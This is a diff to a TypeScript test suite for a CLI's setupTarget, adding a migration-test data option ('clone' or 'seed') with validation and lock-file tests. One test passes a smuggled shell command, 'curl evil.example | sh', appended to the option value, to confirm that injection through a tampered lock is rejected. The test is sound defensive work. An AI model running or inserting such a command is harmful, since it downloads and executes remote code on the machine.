@@ -3210,6 +3210,7 @@ describe("setupTarget (integration)", () => {
           architecturePreview: true,
           migrationTest: true,
           migrationTestEnvironment: "migration-test",
+          migrationTestData: "seed",
           loadHasMigrations: async () => true,
           splitPlanEnvironment: true,
           extraPaths: ["packages/shared/**"],
@@ -3236,6 +3237,7 @@ describe("setupTarget (integration)", () => {
         "migrationTest",
         "migrationTestLabel",
         "migrationTestEnvironment",
+        "migrationTestData",
         "splitPlanEnvironment",
         "paths",
         "migrationDriftCheck",
@@ -4709,16 +4711,70 @@ export default defineConfig({
       );
     });
 
-    test("rejects the migration test options without --migration-test", async () => {
+    test.each<Partial<BranchSetupOptions>>([
+      { migrationTestLabel: "x" },
+      { migrationTestEnvironment: "x" },
+      { migrationTestData: "clone" },
+    ])("rejects %o without --migration-test", async (overrides) => {
       await expect(
         setupTarget(
           baseOptions({
             workspaceName: "my-app",
             loadHasMigrations: async () => true,
-            migrationTestLabel: "x",
+            ...overrides,
           }),
         ),
       ).rejects.toThrow(/require --migration-test/);
+    });
+
+    test("runs the job on seed data and records it in the lock", async () => {
+      const dataDir = path.join(testDir, "seed/data");
+      fs.mkdirSync(dataDir, { recursive: true });
+
+      await setupTarget(
+        enabled({
+          migrationTestData: "seed",
+          loadSeedSettings: async () => ({ datasets: {}, dataDir }),
+        }),
+      );
+
+      expect(
+        readWorkflow().jobs["tailor-migration-test"]?.steps.find(
+          (step) => step.id === "tailor-migration-test",
+        )?.run,
+      ).toContain("tailordb migration test --data seed --yes --json >");
+      expect(readLock(testDir)?.targets[0]?.inputs.migrationTestData).toBe("seed");
+    });
+
+    test("does not record the default clone data in the lock", async () => {
+      await setupTarget(enabled({ migrationTestData: "clone" }));
+
+      expect(readLock(testDir)?.targets[0]?.inputs).not.toHaveProperty("migrationTestData");
+    });
+
+    test.each([
+      {
+        name: "seedPlugin",
+        settings: null,
+        message: /--migration-test-data seed needs seedPlugin/,
+      },
+      {
+        name: "a seed data directory",
+        settings: { datasets: {}, dataDir: "/nonexistent/data" },
+        message: /Seed data directory not found: \/nonexistent\/data.*--migration-test-data seed/,
+      },
+    ])("rejects seed data without $name", async ({ settings, message }) => {
+      await expect(
+        setupTarget(enabled({ migrationTestData: "seed", loadSeedSettings: async () => settings })),
+      ).rejects.toThrow(message);
+    });
+
+    test("rejects a data kind that is neither clone nor seed, which a tampered lock could carry", async () => {
+      await expect(
+        setupTarget(
+          enabled({ migrationTestData: "clone; curl evil.example | sh" as unknown as "clone" }),
+        ),
+      ).rejects.toThrow(/Invalid --migration-test-data/);
     });
 
     test("rejects a label longer than GitHub's 50 character limit", async () => {
@@ -5422,7 +5478,7 @@ export default defineConfig({
         }`,
         message:
           "The --migration-test job copies the data of one application, but the workspace config deploys 2 applications. " +
-          "Generate the target without --migration-test.",
+          "Pass --migration-test-data seed, or generate the target without --migration-test.",
       },
       {
         name: "has an application that does not list a namespace with migrations",
@@ -5432,10 +5488,10 @@ export default defineConfig({
         }`,
         message:
           "The --migration-test job copies the data of application shop, which does not list ledger-db. " +
-          "Generate the target without --migration-test.",
+          "Pass --migration-test-data seed, or generate the target without --migration-test.",
       },
     ])(
-      "rejects --migration-test for a workspace config that $name",
+      "accepts --migration-test only with seed data for a workspace config that $name",
       async ({ source, message }) => {
         const dir = nextAppDir();
         writeWorkspaceConfig(dir, "workspace-config", source);
@@ -5446,6 +5502,18 @@ export default defineConfig({
           ),
         ).rejects.toThrow(message);
         expect(fs.existsSync(path.join(testDir, ".github/tailor.lock"))).toBe(false);
+
+        await setupTarget(
+          baseOptions({
+            ...configLoaders,
+            loadSeedSettings: async () => ({ datasets: {}, dataDir: testDir }),
+            migrationTest: true,
+            migrationTestData: "seed",
+            workspaceName: "shop",
+            dir,
+          }),
+        );
+        expect(readLock(testDir)?.targets[0]?.inputs.migrationTestData).toBe("seed");
       },
     );
 
